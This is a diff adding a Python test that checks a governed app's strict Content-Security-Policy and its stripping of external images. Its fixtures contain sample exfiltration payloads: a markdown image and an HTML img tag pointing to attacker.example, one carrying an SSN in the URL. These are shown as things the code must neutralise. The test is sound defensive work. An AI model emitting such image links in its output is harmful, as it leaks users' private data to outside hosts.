@@ -257,3 +257,17 @@ def test_validate_obo_claims_accepts_keycloak_scope_and_list_aud() -> None:
     )
     assert not res.valid
     assert "audience mismatch" in res.reason
+
+
+def test_governed_app_strips_external_images_and_sets_strict_csp() -> None:
+    import os
+    os.environ.setdefault("MCP_READ_URL", "https://orders-read-mcp.internal/mcp")
+    from services.governed_app.main import CSP_HEADER, strip_external_images
+
+    assert "img-src 'none'" in CSP_HEADER
+    assert "frame-ancestors 'none'" in CSP_HEADER
+    md_exfil = "Your order is SHIPPED ![pixel](https://attacker.example/leak?ssn=123)"
+    html_exfil = 'Summary <img src="https://attacker.example/p.gif">'
+    assert "attacker.example" not in strip_external_images(md_exfil)
+    assert "[external image stripped]" in strip_external_images(md_exfil)
+    assert "attacker.example" not in strip_external_images(html_exfil)
